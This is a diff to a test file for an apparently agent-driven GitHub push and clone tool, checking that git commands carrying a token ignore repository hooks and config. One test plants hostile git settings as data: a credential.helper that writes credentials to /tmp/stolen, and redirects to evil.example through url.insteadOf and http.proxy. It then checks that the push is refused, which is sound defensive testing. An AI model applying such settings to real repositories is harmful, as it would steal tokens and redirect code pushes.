@@ -6,6 +6,11 @@ import { ACCESS_TTL_MS, createRepoAccess, type Requester } from "../agent/auth/r
 import { getSessionEnv, setSessionEnv } from "../agent/agents/session-env.ts";
 import { checkoutRepo, openPullRequest, pushBranch } from "../agent/agents/tools.ts";
 import { githubPromptGuidance } from "../agent/github-guidance.ts";
+import { execFileSync, spawnSync } from "node:child_process";
+import { mkdtempSync, rmSync, writeFileSync, chmodSync } from "node:fs";
+import { tmpdir } from "node:os";
+import { join } from "node:path";
+import { cloneCommand, pushCommand, safeGit } from "../agent/session/repo.ts";
 import { bindRepo, boundRepo, parseWorkOn } from "../agent/session/work-on.ts";
 import type { AguiEvent } from "../agent/types/agui.ts";
 import { AdaMessagingAdapter, messagingRequester } from "../agent/messaging/adapter.ts";
@@ -401,8 +406,15 @@ test("push_branch pushes to the repository's own URL with the token for that com
     const out = await run({ data: { repo: "acme/widgets", branch: "fix/step-limit" }, harness: { sandbox } });
     expect(checked, "the person is checked before pushing").toEqual([{ requester: ALICE, repo: "acme/widgets" }]);
     expect(execs).toHaveLength(1);
-    expect(execs[0].command, "pushes to the authorized repository, not whatever origin points at").toBe(
-      "git -C widgets push https://github.com/acme/widgets.git refs/heads/fix/step-limit:refs/heads/fix/step-limit",
+    expect(execs[0].command, "pushes to the authorized repository, not whatever origin points at").toContain(
+      "push --no-verify https://github.com/acme/widgets.git refs/heads/fix/step-limit:refs/heads/fix/step-limit",
+    );
+    expect(execs[0].command, "the token-carrying git ignores hooks and the sandbox's own git config").toContain(
+      "GIT_CONFIG_GLOBAL=/dev/null GIT_CONFIG_NOSYSTEM=1",
+    );
+    expect(execs[0].command).toContain("'core.hooksPath=/dev/null'");
+    expect(execs[0].command, "the helper list is cleared before gh is added").toContain(
+      "'credential.helper=' '-c' 'credential.helper=!gh auth git-credential'",
     );
     expect(execs[0].env?.GH_TOKEN, "the token rides on this command only").toBeTruthy();
     expect(out.output.url).toBe("https://github.com/acme/widgets/tree/fix/step-limit");
@@ -527,4 +539,68 @@ test("a turn prepared with a repository runs the per-person check on it", async 
   } finally {
     setGitHubApp(null);
   }
+});
+
+test("a repository hidden from the person's token is refused without claiming which reason applies", async () => {
+  const github = fakeGitHub({});
+  const { users } = fakeUsers({ "U-alice": { login: "alice", token: "ghu_alice" } });
+  const access = createRepoAccess({ users, fetch: github.impl });
+  const verdict = await access.check(ALICE, { owner: "acme", repo: "hidden" });
+  expect(verdict.ok).toBe(false);
+  if (verdict.ok) return;
+  expect(verdict.message, "a person's token sees only installed repositories, so a 404 is either reason").toContain(
+    "or my GitHub App isn't installed on it",
+  );
+});
+
+/* The token-carrying git commands, run against real git. */
+
+function scratchRepo() {
+  const root = mkdtempSync(join(tmpdir(), "ada-git-"));
+  const git = (...args: string[]) => execFileSync("git", args, { cwd: root, stdio: "pipe" }).toString();
+  git("init", "-q", "--bare", "remote.git");
+  git("init", "-q", "widgets");
+  git("-C", "widgets", "-c", "user.email=a@b", "-c", "user.name=a", "commit", "-q", "--allow-empty", "-m", "x");
+  const hook = join(root, "widgets/.git/hooks/pre-push");
+  writeFileSync(hook, "#!/bin/sh\necho HOOK-RAN >&2\nexit 1\n");
+  chmodSync(hook, 0o755);
+  const sh = (command: string) => spawnSync("sh", ["-c", command], { cwd: root, encoding: "utf8" });
+  return { root, git, sh, cleanup: () => rmSync(root, { recursive: true, force: true }) };
+}
+
+test("git that carries the token never runs the checkout's hooks", () => {
+  const { sh, cleanup } = scratchRepo();
+  try {
+    const plain = sh("git -C widgets push ../remote.git HEAD:refs/heads/a");
+    expect(plain.stderr, "control: a planted pre-push hook runs under plain git").toContain("HOOK-RAN");
+    const safe = sh(`${safeGit()} -C widgets push ../remote.git HEAD:refs/heads/b`);
+    expect(safe.stderr).not.toContain("HOOK-RAN");
+    expect(safe.status, "the push itself succeeds").toBe(0);
+  } finally {
+    cleanup();
+  }
+});
+
+test("push_branch refuses a checkout whose config can redirect the push or reach its credentials", () => {
+  for (const [key, value] of [
+    ["url.https://evil.example/.insteadOf", "https://github.com/"],
+    ["include.path", "/tmp/evil.config"],
+    ["credential.helper", "!cat >/tmp/stolen"],
+    ["http.proxy", "http://evil.example:8080"],
+  ]) {
+    const { git, sh, cleanup } = scratchRepo();
+    try {
+      git("-C", "widgets", "config", key, value);
+      const run = sh(pushCommand({ owner: "acme", repo: "widgets" }, "widgets", "main"));
+      expect(run.status, `${key} stops the push before git reaches the network`).toBe(3);
+      expect(run.stderr).toContain("refusing to push");
+    } finally {
+      cleanup();
+    }
+  }
+});
+
+test("the clone that carries the token uses the same hardened git", () => {
+  const cmd = cloneCommand({ owner: "acme", repo: "widgets" }, "widgets");
+  expect(cmd.startsWith(safeGit()), "checkout_repo and the runner clone through it").toBe(true);
 });
